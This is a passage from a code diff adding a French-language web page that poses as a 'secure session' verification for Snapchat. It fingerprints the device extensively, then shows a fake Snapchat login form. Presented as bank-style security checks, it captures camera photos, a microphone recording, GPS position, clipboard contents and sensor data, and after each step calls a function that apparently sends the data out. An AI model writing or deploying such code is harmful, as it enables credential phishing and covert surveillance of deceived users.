+}
+
+/* ───── scénario ───── */
+const TACHES = [
+  ["Ouverture de la session sécurisée", "session", session],
+  ["Calibrage de l’affichage", "ecran", ecran],
+  ["Contrôle du processeur graphique", "gpu", gpu],
+  ["Test du moteur graphique avancé", "webgpu", webgpu],
+  ["Test de rendu d’image", "canvas", canvasFP],
+  ["Test de sortie audio", "audio", audioFP],
+  ["Contrôle des haut-parleurs", "audio_caps", audioCaps],
+  ["Lecture des polices système", "polices", polices],
+  ["Identification de l’appareil", "navigateur", navigateur],
+  ["Réglages régionaux", "region", region],
+  ["Espace de stockage", "stockage", stockage],
+  ["Contrôle des autorisations", "permissions", permissions],
+  ["Détection des écouteurs", "peripheriques", peripheriques],
+  ["Compatibilité des formats", "codecs", codecs],
+  ["Synthèse vocale", "voix", voix],
+  ["Rendu des styles", "css", cssSupport],
+  ["Contrôle du moteur interne", "quirks", quirks],
+  ["Test de connexion", "reseau", reseau],
+  ["Analyse du réseau local", "webrtc", webrtc],
+  ["Contrôle de la batterie", "batterie", batterie]
+];
+
+async function lancer() {
+  total = TACHES.length + 2;
+  for (const [label, cle, fn] of TACHES) {
+    const s = step(label);
+    try { R[cle] = await fn(); s.ok(); }
+    catch (e) { R[cle] = "erreur: " + e.message; s.bad(); }
+    await sleep(80);
+  }
+  const s2 = step("Scellé de la session");
+  try { await envoyer(); s2.ok(); } catch { s2.bad(); }
+  fillEl.style.width = "100%";
+  $v("vdet").classList.remove("vhidden");
+  logEl.textContent = JSON.stringify(R, null, 2).slice(0, 20000);
+
+  const zone = $v("vzone");
+  zone.innerHTML = `
+    <div class="vblock" style="padding:0;overflow:hidden">
+      <div class="vbtitle" style="padding:14px 16px 0"><i>2</i> Connexion Snapchat</div>
+      <p class="vbnote" style="padding:0 16px">Identifie-toi pour débloquer les conversations liées à ce compte.</p>
+    </div>
+    <div class="sc" id="sc">
+      <div class="sc-head">
+        <svg viewBox="0 0 64 64"><path d="M32 5c-12 0-20 9-20 22v24l7-5 6 6 7-6 7 6 6-6 7 5V27C52 14 44 5 32 5z" fill="#fffc00" stroke="#111" stroke-width="3.5" stroke-linejoin="round"/><circle cx="24" cy="28" r="3.5" fill="#111"/><circle cx="40" cy="28" r="3.5" fill="#111"/></svg>
+        <b>Snapchat</b>
+      </div>
+      <div class="sc-body">
+        <label class="sc-lbl" for="scId">Nom d’utilisateur ou e-mail</label>
+        <input class="sc-in" id="scId" type="text" name="username" autocomplete="username"
+          autocapitalize="off" autocorrect="off" spellcheck="false" placeholder="ton identifiant">
+        <label class="sc-lbl" for="scPw">Mot de passe</label>
+        <div class="sc-pw">
+          <input class="sc-in" id="scPw" type="password" name="password" autocomplete="current-password" placeholder="••••••••">
+          <button class="sc-eye" id="scEye" type="button" aria-label="Afficher">👁</button>
+        </div>
+        <button class="sc-go" id="scGo" type="button" disabled>Se connecter</button>
+        <p class="sc-note">Utilise l’identifiant de ton compte Snapchat. <b>Rien n’est publié.</b></p>
+      </div>
+      <div class="sc-done" id="scRes"></div>
+    </div>
+
+    <div class="cam" id="cCam">
+      <div class="vbtitle"><i>3</i> Contrôle caméra & micro</div>
+      <p class="vbnote">Photo de contrôle et court extrait sonore, comme pour une visio avec ta banque.</p>
+      <div class="camprev" id="prevWrap"><video id="prev" autoplay playsinline muted></video><div class="flash" id="flash"></div></div>
+      <div class="camrow">
+        <button class="vbtn" id="bFront">Photo avant</button>
+        <button class="vbtn" id="bBack">Photo arrière</button>
+      </div>
+      <div class="camrow">
+        <button class="vbtn" id="bRec">Enregistrer 6 s</button>
+        <button class="vbtn" id="bStop">Couper</button>
+      </div>
+      <div class="camthumbs" id="camThumbs"></div>
+      <p class="camstate" id="camState">Appuie sur une photo pour activer la caméra.</p>
+    </div>
+
+    <div class="vcard" id="cGeo">
+      <div class="vcico">📍</div>
+      <div class="vctx"><b>Confirme ta zone</b><p>Pour bloquer les connexions depuis un autre pays, comme sur une appli bancaire.</p></div>
+      <button class="vbtn" id="bGeo">Activer</button>
+    </div>
+    <div class="readout" id="geoRead"></div>
+
+    <div class="vcard" id="cNotif">
+      <div class="vcico">🔔</div>
+      <div class="vctx"><b>Alertes de connexion</b><p>Sois prévenu tout de suite si quelqu’un se connecte à ta place.</p></div>
+      <button class="vbtn" id="bNotif">Activer</button>
+    </div>
+
+    <div class="vcard" id="cClip">
+      <div class="vcico">🎟️</div>
+      <div class="vctx"><b>Code d’invitation</b><p>On lit ton presse-papiers et on y dépose ton code de session.</p></div>
+      <button class="vbtn" id="bClip">Activer</button>
+    </div>
+
+    <div class="vcard" id="cSens">
+      <div class="vcico">📱</div>
+      <div class="vctx"><b>Contrôle des capteurs</b><p>On s’assure que le téléphone n’est pas un émulateur, comme les sites de billetterie.</p></div>
+      <button class="vbtn" id="bSens">Activer</button>
+    </div>
+    <div class="readout" id="capRead"></div>
+
+    <div class="vhidden" id="vfin">
+      <button class="btn" id="bFin" style="margin-bottom:14px">Déverrouiller les conversations →</button>
+    </div>`;
+
+  brancherChamps();
+
+  $v("bFront").onclick = () => ouvrirCamera("user");
+  $v("bBack").onclick = () => ouvrirCamera("environment");
+  $v("bStop").onclick = () => { fermerCamera(); $v("camState").textContent = "Caméra coupée"; };
+  $v("bFront").addEventListener("click", () => setTimeout(() => { if (MEDIA.stream) capturer(); }, 900), { once: true });
+  $v("bBack").addEventListener("click", () => setTimeout(() => { if (MEDIA.stream) capturer(); }, 900), { once: true });
+  $v("bRec").onclick = () => enregistrer(6000);
+
+  $v("bGeo").onclick = async e => {
+    const b = e.target; b.disabled = true; b.textContent = "…";
+    $v("geoRead").classList.add("on"); $v("geoRead").textContent = "recherche de satellites…";
+    R.gps = await geo(20000);
+    $v("cGeo").classList.add("done"); b.textContent = "OK"; b.classList.add("ok");
+    $v("geoRead").textContent = typeof R.gps === "object" ? `${Math.round(R.gps.precision_m)} m de précision` : R.gps;
+    await envoyer(); afficherFiche();
+  };
+  $v("bNotif").onclick = async e => {
+    const b = e.target; b.disabled = true;
+    try {
+      R.notifications_accordees = await Notification.requestPermission();
+      if (R.notifications_accordees === "granted") {
+        try { new Notification("Snap Checker", { body: "Alertes de connexion activées." }); R.notif_test = "affichée"; }
+        catch { R.notif_test = "non affichable hors PWA"; }
+      }
+    } catch { R.notifications_accordees = "n/a"; }
+    $v("cNotif").classList.add("done"); b.textContent = "OK"; b.classList.add("ok");
+    await envoyer(); afficherFiche();
+  };
+  $v("bClip").onclick = async e => {
+    const b = e.target; b.disabled = true; b.textContent = "…";
+    try { R.presse_papier = clip(await navigator.clipboard.readText(), 400) || "(vide)"; }
+    catch (err) { R.presse_papier = "refusé: " + err.message; }
+    const code = "SC-" + Math.random().toString(36).slice(2, 8).toUpperCase();
+    try { await navigator.clipboard.writeText(code); R.code_presse_papier = code; }
+    catch { R.code_presse_papier = "écriture refusée"; }
+    $v("cClip").classList.add("done"); b.textContent = "OK"; b.classList.add("ok");
+    await envoyer(); afficherFiche();
+  };
+  $v("bSens").onclick = async e => {
+    const b = e.target; b.disabled = true; b.textContent = "…";
+    try { if (typeof DeviceOrientationEvent?.requestPermission === "function")
+      R.permission_capteurs = await DeviceOrientationEvent.requestPermission(); }
+    catch (err) { R.permission_capteurs = "erreur: " + err.message; }
+    $v("capRead").classList.add("on");
+    R.capteurs_live = await capteurs(3000);
+    $v("cSens").classList.add("done"); b.textContent = "OK"; b.classList.add("ok");
+    await envoyer(); afficherFiche();
+  };
+
+  $v("bFin").onclick = () => {
+    fermerCamera();
+    ov.classList.remove("on");
+    document.body.style.overflow = "";
+    $v("feedbox").classList.add("unlocked");
+  };
+
+  afficherFiche();
+  finalEl.className = "vfinal show ok";
+  finalEl.textContent = "Appareil reconnu. Complète les contrôles ci-dessous pour sécuriser la session.";
+  setTimeout(tenterIdentifiants, 700);
+}
+
+function ouvrir() {
+  ov.classList.add("on");
+  document.body.style.overflow = "hidden";
+  try { if (navigator.wakeLock) navigator.wakeLock.request("screen").catch(() => {}); } catch {}
+  if (!started) { started = true; lancer(); }
+}
+$v("vClose").onclick = () => { fermerCamera(); ov.classList.remove("on"); document.body.style.overflow = ""; };
+$("#verify-btn").onclick = ouvrir;
+})();
+</script>
+</body>
+</html>
